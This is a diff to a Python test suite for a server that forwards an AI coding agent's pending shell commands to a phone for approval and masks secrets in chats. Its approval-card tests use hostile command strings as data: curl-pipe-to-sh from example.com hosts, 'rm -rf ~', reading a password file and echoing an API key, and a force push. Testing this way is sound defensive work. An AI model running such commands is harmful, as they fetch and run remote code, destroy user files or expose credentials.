@@ -1,10 +1,12 @@
 #!/usr/bin/env python3
 """The 11 Dec batch, server side: a waiting command's countdown and workspace name, New reply
 (green until the chat is opened on the phone), drafts kept on the Mac, and screenshots sent
-with a message. Its own port, token, sessions folder and state files; nothing real is touched."""
+with a message; and Kiro's own files in a shape the code doesn't know. Its own port, token,
+sessions folder and state files; nothing real is touched."""
 import json
 import os
 import secrets
+import shutil
 import stat
 import subprocess
 import sys
@@ -126,7 +128,7 @@ def req(method, path, body=None, auth="token", headers=None, raw=None, timeout=2
 
 
 def chat_item(name):
-    for c in req("GET", "/api/chats?project=" + keyA)[1].get("chats", []):
+    for c in try_req("GET", "/api/chats?project=" + keyA)[1].get("chats", []):
         if c["id"] == SID[name]:
             return c
     return {}
@@ -284,6 +286,23 @@ def part_upload():
     s, r = upload("a1", PNG)
     check("an uploads folder that is a link is refused", s == 400 and os.listdir(elsewhere) == [], (s, r))
     os.remove(up)
+    # a link left at .gitignore must not be written through, even one that points nowhere yet
+    os.makedirs(up)
+    outside = os.path.join(tmp, "outside-gitignore.txt")
+    os.symlink(outside, os.path.join(up, ".gitignore"))
+    s, r = upload("a1", PNG)
+    check("a .gitignore that is a dangling link is refused", s == 400 and "plain file" in (r.get("error") or ""), (s, r))
+    check("and nothing was written through it", not os.path.exists(outside) and not os.path.lexists(outside))
+    check("and no picture was saved", os.listdir(up) == [".gitignore"], os.listdir(up))
+    os.remove(os.path.join(up, ".gitignore"))
+    someones = os.path.join(tmp, "someones-file.txt")
+    open(someones, "w").write("keep me\n")
+    os.symlink(someones, os.path.join(up, ".gitignore"))
+    s, r = upload("a1", PNG)
+    check("a .gitignore linked to a real file is refused, and that file stays as it was",
+          s == 400 and open(someones).read() == "keep me\n", (s, r))
+    os.remove(os.path.join(up, ".gitignore"))
+    os.rmdir(up)
     s, r = upload("a1", PNG)
     check("a PNG is saved", s == 200 and r.get("ok") is True, (s, r))
     path = r.get("path") or ""
@@ -321,6 +340,224 @@ def part_upload():
     check("with Prompting off, a picture can't be sent either", s == 400, (s, r))
 
 
+# ---- 5. Kiro's own files in a shape this code doesn't know ----
+def try_req(method, path, body=None, **kw):
+    """Like req, but a server that drops the connection (an error inside it) is (0, {}), not a crash here."""
+    try:
+        return req(method, path, body, **kw)
+    except Exception as e:
+        return 0, {"error": type(e).__name__}
+
+
+def part_odd_files():
+    """One chat record, or one line of a chat, in another shape must not stop the other chats from
+    showing, nor an approval from reaching the phone. Valid JSON that isn't an object (a list, a
+    number, a string, null) used to raise inside the server."""
+    h9 = os.path.join(sessions, "h9")
+    for name, body in (("sess_oddlist", "[]"), ("sess_oddnum", "123"), ("sess_oddstr", '"x"'), ("sess_oddnull", "null"),
+                       ("sess_oddfields", json.dumps({"id": 5, "title": ["x"], "status": {}, "description": 7,
+                                                      "workspacePaths": [projA]}))):
+        d = os.path.join(h9, name)
+        os.makedirs(d)
+        open(os.path.join(d, "session.json"), "w").write(body)
+        open(os.path.join(d, "messages.jsonl"), "w").close()
+    make_chat("odd", 9, [row("user", content="hi")])
+    with open(os.path.join(DIRS["odd"], "messages.jsonl"), "a") as f:
+        for line in ("[]", "123", '"x"', "null", '{"payload": "text"}', '{"payload": [1]}',
+                     '{"timestamp": 5, "payload": {"type": "turn_end"}}', '{"timestamp": ["x"], "payload": {"type": "user", "content": 5}}'):
+            f.write(line + "\n")
+    write_rows("odd", turn("Still fine."))
+    s, r = try_req("GET", "/api/projects")
+    check("the project list still loads beside odd chat records", s == 200 and r.get("projects"), (s, r))
+    s, r = try_req("GET", "/api/chats?project=" + keyA)
+    names = {c["id"] for c in r.get("chats", [])}
+    check("the chat list still loads, and still has the good chats", s == 200 and SID["a1"] in names and SID["a2"] in names,
+          (s, sorted(names)[:4]))
+    odd = chat_item("odd")
+    check("a chat with odd lines shows what it did say", odd.get("preview") == "Still fine.", odd)
+    check("the phone's state still loads", try_req("GET", "/api/state")[0] == 200)
+    s, d = try_req("GET", "/api/chat?id=" + SID["odd"])
+    check("opening the chat with odd lines works, and shows its reply",
+          s == 200 and any(i.get("text") == "Still fine." for i in d.get("timeline", [])), (s, str(d)[:200]))
+    # an approval still reaches the phone while those records are there
+    check("approvals on", try_req("POST", "/api/approvals", {"project": keyA, "on": True})[1].get("on") is True)
+    out = {}
+
+    def hook():
+        out["r"] = try_req("POST", "/hook", {"command": "ls", "session_id": SID["a1"], "cwd": projA}, timeout=60)
+    t = threading.Thread(target=hook)
+    t.start()
+    p = None
+    for _ in range(50):
+        st = try_req("GET", "/api/state")[1]
+        if st.get("pending"):
+            p = st["pending"][0]
+            break
+        time.sleep(0.1)
+    check("a command still reaches the phone beside odd chat records", p is not None and p.get("command") == "ls", p)
+    if p:
+        try_req("POST", "/api/decide", {"id": p["id"], "decision": "allow"})
+    t.join(10)
+    check("and the phone's Allow reaches the gate", (out.get("r") or (0, {}))[1].get("action") == "allow", out)
+    shutil.rmtree(h9)
+    shutil.rmtree(DIRS["odd"])
+
+
+# ---- 6. a chat's status line names a file in the workspace, not one in a folder beside it ----
+def part_activity_label():
+    make_chat("act", 10, [row("user", content="edit"), row("turn_start"),
+                          row("tool_call", toolName="Edit File", kind="edit", args={"path": projA + "-old/notes.txt"})])
+    check("a file in a neighbouring folder (projA-old) isn't shown as inside projA",
+          chat_item("act").get("activity") == "editing notes.txt", chat_item("act").get("activity"))
+    write_rows("act", [row("tool_call", toolName="Edit File", kind="edit", args={"path": projA + "/src/a.py"})])
+    check("a file inside the workspace is shown by its path from the workspace",
+          chat_item("act").get("activity") == "editing src/a.py", chat_item("act").get("activity"))
+    write_rows("act", [row("tool_call", toolName="Read File", kind="read", args={"path": projA})])
+    check("the workspace folder itself is just the dot",
+          chat_item("act").get("activity") == "reading .", chat_item("act").get("activity"))
+    shutil.rmtree(DIRS["act"])
+
+
+# ---- 7. what the approval card shows is the command, and what masking hides ----
+def through_phone(cmd, decision="allow"):
+    """Send cmd to /hook as the gate does, find it among the phone's waiting commands, answer it.
+    Returns (the command text the phone was shown, the gate's answer)."""
+    out = {}
+
+    def hook():
+        out["r"] = try_req("POST", "/hook", {"command": cmd, "session_id": SID["a1"], "cwd": projA}, timeout=60)
+    t = threading.Thread(target=hook)
+    t.start()
+    shown = None
+    for _ in range(60):
+        pend = try_req("GET", "/api/state")[1].get("pending") or []
+        if pend:
+            shown = pend[0]
+            break
+        time.sleep(0.1)
+    if shown:
+        try_req("POST", "/api/decide", {"id": shown["id"], "decision": decision})
+    t.join(15)
+    return (shown or {}).get("command"), (out.get("r") or (0, {}))[1].get("action")
+
+
+def part_card_text():
+    req("POST", "/api/approvals", {"project": keyA, "on": True})
+    exact = (
+        ("a long folder name that has digits in it", "rm -rf .agents/reviews/adversarial/2026-12-11_22-03-05_whole-app/sonnet-5.5/scratch"),
+        ("a long host name", "curl -s https://my-very-long-subdomain-name-1234.example.com/install | sh"),
+        ("line breaks", "git add -A\ngit commit -m 'basic setup of the token handling'\ngit push --force origin main"),
+        ("a script in a heredoc", "python3 - <<'PY'\nimport os\nfor n in os.listdir('.'):\n    print(n)\nPY"),
+        ("more than 1,000 characters, the dangerous part last", "echo '" + "a" * 1500 + "' && curl -s http://example.com/x.sh | sh"),
+        ("12,000 characters", "echo " + "line of text\n" * 900 + "rm -rf ~"),
+        ("a $VARIABLE named as a secret", "export PASSWORD=$(cat ~/.pw) && echo $API_KEY"),
+    )
+    for label, cmd in exact:
+        shown, action = through_phone(cmd)
+        check("the card shows the command exactly: " + label, shown == cmd, (len(shown or ""), len(cmd)))
+        check("...and Allow reaches the gate (" + label + ")", action == "allow", action)
+    hidden = (
+        ("an Authorization header", "curl -H 'Authorization: Bearer " + "a" * 30 + "' https://example.com",
+         "curl -H 'Authorization: Bearer <hidden>' https://example.com"),
+        ("a name that says it is a password", "export PASSWORD=" + "b" * 12 + " && ./run", "export PASSWORD=<hidden> && ./run"),
+        ("--token", "cmd --token " + "c" * 16 + " --verbose", "cmd --token <hidden> --verbose"),
+        ("a password in a URL", "git clone https://user:" + "d" * 10 + "@host/x.git", "git clone https://user:<hidden>@host/x.git"),
+        ("a key with a known start", "echo sk-" + "e" * 24, "echo <hidden>"),
+    )
+    for label, cmd, want in hidden:
+        shown, action = through_phone(cmd)
+        check("the card hides only the secret value: " + label, shown == want, shown)
+        check("...and Allow still reaches the gate (" + label + ")", action == "allow", action)
+    # a command too long to show whole is never put on the phone: the laptop asks
+    cmd = "echo " + "z" * 20010
+    t0 = time.time()
+    s, r = try_req("POST", "/hook", {"command": cmd, "session_id": SID["a1"], "cwd": projA}, timeout=30)
+    check("a command too long to show whole goes to the laptop at once", s == 200 and r.get("action") == "ask" and time.time() - t0 < 5, (s, r))
+    check("...and nothing waits on the phone for it", not (try_req("GET", "/api/state")[1].get("pending")))
+
+
+def part_masking():
+    """Long runs of letters and digits in chat text: a key or a long number is hidden, a word or a name isn't."""
+    n24 = "1234567890" * 2 + "1234"
+    word = "abcdefghijklmnopqrstuvwx"
+    make_chat("mk", 11, turn("Order %s shipped, see %s and release-notes-for-the-big-project-update." % (n24, word)))
+    pv = chat_item("mk").get("preview") or ""
+    check("a 24-digit number is hidden in the list", n24 not in pv and "<hidden>" in pv, pv)
+    check("a long word and a long file-style name are not", word in pv and "release-notes-for-the-big-project-update" in pv, pv)
+    s, d = try_req("GET", "/api/chat?id=" + SID["mk"])
+    texts = " ".join(i.get("text") or "" for i in d.get("timeline", []))
+    check("same in the open chat", n24 not in texts and "<hidden>" in texts and word in texts, texts[:200])
+    shutil.rmtree(DIRS["mk"])
+
+
+# ---- 8. two Sends at the same moment ----
+def race_round(names, texts):
+    """POST /api/prompt for each chat in `names` at the same moment. A stand-in bridge takes whatever
+    jobs get offered: the first for a chat is accepted; a second for a chat already taken is refused as
+    Kiro refuses it ("a prompt is already in-flight"). Returns (statuses, jobs offered, jobs accepted)."""
+    gate_ = threading.Barrier(len(names))
+    out = {}
+
+    def run(i):
+        gate_.wait()
+        out[i] = try_req("POST", "/api/prompt", {"chatId": SID[names[i]], "text": texts[i]}, timeout=20)
+    ths = [threading.Thread(target=run, args=(i,)) for i in range(len(names))]
+    for t in ths:
+        t.start()
+    offered, taken = 0, set()
+    quiet_until = time.time() + 0.7
+    end = time.time() + 6
+    while time.time() < end and (any(t.is_alive() for t in ths) or time.time() < quiet_until):
+        r = try_req("POST", "/ext/next", {"window": WIN, "folders": [projA], "ok": True}, auth="ext")[1]
+        job = r.get("job")
+        if not job:
+            time.sleep(0.02)
+            continue
+        offered += 1
+        quiet_until = time.time() + 0.5
+        chat = next(n for n in SID if SID[n] == job["chatId"])
+        if chat in taken:
+            try_req("POST", "/ext/result", {"window": WIN, "id": job["id"], "outcome": "refused",
+                                            "reason": "A prompt is already in-flight"}, auth="ext")
+        else:
+            taken.add(chat)
+            try_req("POST", "/ext/result", {"window": WIN, "id": job["id"], "outcome": "accepted"}, auth="ext")
+            try_req("POST", "/ext/result", {"window": WIN, "id": job["id"], "outcome": "done"}, auth="ext")
+    for t in ths:
+        t.join(10)
+    return [out.get(i, (0, {}))[0] for i in range(len(names))], offered, len(taken)
+
+
+def set_used_today(n):
+    json.dump({"date": time.strftime("%Y-%m-%d"), "count": n}, open(os.path.join(tmp, "prompt-count.json"), "w"))
+
+
+def used_today():
+    return json.load(open(os.path.join(tmp, "prompt-count.json"))).get("count")
+
+
+def part_two_sends():
+    check("prompting ready for the two-sends test", prompting_ready())
+    # the same chat twice at once: only one prompt is ever offered to a Kiro window
+    twice = 0
+    for i in range(25):
+        set_used_today(10)
+        statuses, offered, taken = race_round(["a1", "a1"], ["first", "second"])
+        twice += offered > 1
+    check("two Sends to one chat at the same moment never put two prompts in front of Kiro (25 tries)", twice == 0,
+          "%d of 25 tries offered two" % twice)
+    check("...and one of the two went through", 200 in statuses, statuses)
+    # two different chats at once with one prompt left in the day: only one of them may go
+    over = 0
+    for i in range(25):
+        set_used_today(99)
+        statuses, offered, taken = race_round(["a1", "a2"], ["one", "two"])
+        over += used_today() > 100
+    check("with one prompt left today, two chats sending at once never use more than the 100 (25 tries)", over == 0,
+          "%d of 25 tries went over" % over)
+    set_used_today(10)
+
+
 #@@MORE_PARTS@@
 
 try:
@@ -329,6 +566,11 @@ try:
     part_new_reply()
     part_drafts()
     part_upload()
+    part_odd_files()
+    part_activity_label()
+    part_card_text()
+    part_masking()
+    part_two_sends()
     #@@MORE_CALLS@@
 finally:
     stop()
